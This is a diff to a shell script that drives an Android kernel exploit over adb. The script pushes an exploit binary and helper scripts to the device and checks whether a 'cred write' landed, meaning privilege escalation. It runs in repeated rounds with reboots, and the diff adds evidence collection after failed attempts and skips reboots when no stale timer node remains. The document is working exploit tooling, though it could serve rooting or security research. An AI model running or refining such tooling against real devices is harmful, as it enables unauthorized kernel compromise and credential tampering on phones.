@@ -61,7 +61,8 @@ fi
 # ---- push --------------------------------------------------------------
 A push "$BIN" /data/local/tmp/timer_ipa2453 >/dev/null 2>&1 || die "push failed"
 A push "$PROBE" /data/local/tmp/probe.sh >/dev/null 2>&1 || die "push failed"
-A shell "chmod 755 /data/local/tmp/timer_ipa2453 /data/local/tmp/probe.sh" >/dev/null 2>&1
+A push "$HERE/collect.sh" /data/local/tmp/collect.sh >/dev/null 2>&1 || true
+A shell "chmod 755 /data/local/tmp/timer_ipa2453 /data/local/tmp/probe.sh /data/local/tmp/collect.sh" >/dev/null 2>&1
 LOG="/data/local/tmp/timer_${MODE}.log"
 
 # ---- preflight (read only, must pass before anything risky) ----------
@@ -85,6 +86,11 @@ if [ -n "$PF" ]; then
     warn "the exploit would fail and leave the kernel holding a stale node - fix this first"
     warn "the full log is also on the device: /data/local/tmp/preflight.log"
     exit 3
+  fi
+  FAILS=$(echo "$PF" | grep "FAIL]" | sed "s/^ *//")
+  if [ -n "$FAILS" ]; then
+    warn "preflight reported failing check(s) that are not on the blocking list:"
+    echo "$FAILS" | sed "s/^/    /"
   fi
   say "preflight ok - the profile matches this device"
 else
@@ -165,13 +171,34 @@ EOF
     miss)
       warn "the child never reported back (vr.ko or the cred write did not land)"
       echo "$LOGTXT" | tail -25
+      say "collecting the raw evidence from the device (read only, no reboot)"
+      A shell "sh /data/local/tmp/collect.sh" >/dev/null 2>&1 || true
+      A pull /data/local/tmp/collect.txt ./collect.txt >/dev/null 2>&1 || true
+      if [ -f ./collect.txt ]; then
+        say "evidence saved to ./collect.txt - the decisive lines:"
+        grep -E 'child_report|child_status|\[child|Uid:|Gid:|Cap|selinux|getenforce|BTF|readable|woke|write_report' ./collect.txt 2>/dev/null | head -60 | sed "s/^/    /"
+      else
+        warn "could not pull the evidence file"
+      fi
       ;;
     *)
       warn "no verdict yet (timeout or empty log)"
       echo "$LOGTXT" | tail -25
       ;;
   esac
-  [ "$r" -lt "$ROUNDS" ] && reboot_device
+  if [ "$r" -lt "$ROUNDS" ]; then
+    # The binary knows whether the kernel still holds a stale timer node.
+    # Rebooting when it does not only costs the user a boot; it also hides
+    # the state we need to look at.
+    case "$LOGTXT" in
+      *"all exploit plants were reclaimed"*)
+        say "no stale node was left behind - skipping the reboot"
+        ;;
+      *)
+        reboot_device
+        ;;
+    esac
+  fi
   r=$((r + 1))
 done
 
